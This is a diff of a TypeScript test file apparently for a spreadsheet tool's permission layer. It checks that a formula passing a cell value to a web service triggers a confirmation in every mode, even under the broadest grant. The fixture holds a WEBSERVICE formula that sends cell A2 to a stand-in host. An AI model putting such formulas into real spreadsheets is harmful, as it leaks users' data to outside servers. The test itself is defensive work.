@@ -83,13 +83,15 @@ test('access.documents: one in a place that starts things asks each time, with f
 test('access.documents: a formula that hands the value to a service asks each time, in every mode', async (t) => {
   const rows = [['Price'], [4], [{ v: 1, f: '_xlfn.WEBSERVICE("https://a.example/?q="&A2)' }]];
   const changes = [{ op: 'set', sheet: 'Data', cells: [{ ref: 'A2', value: { n: '5' } }] }];
+  // A permission as wide as they come: also after text from outside, and where it could tell something.
+  const covers = { coversTainted: true, coversDisclosure: true };
   for (const by of ['full access', 'permission', 'run_everything'])
     await t.test(by, async (t) => {
       const x = await withAccess(t, by === 'full access');
       x.put('papers/sums.xlsx', oneSheet(rows));
       x.put(`papers/${NOT_PLAIN}`, PRICES);
-      if (by === 'permission')
-        x.p.grant({ tool: 'sheet', operation: 'edit', subject: { kind: 'folder', folderId: x.folderId } });
+      const subject = { kind: 'folder' as const, folderId: x.folderId };
+      if (by !== 'full access') x.p.grant({ ...{ tool: 'sheet', operation: 'edit', subject }, ...covers });
       const mode = by === 'run_everything' ? by : 'ask';
       const change = async (name: string, more?: JsonObject): Promise<Called> => {
         const w = await x.p.atWork({ mode });
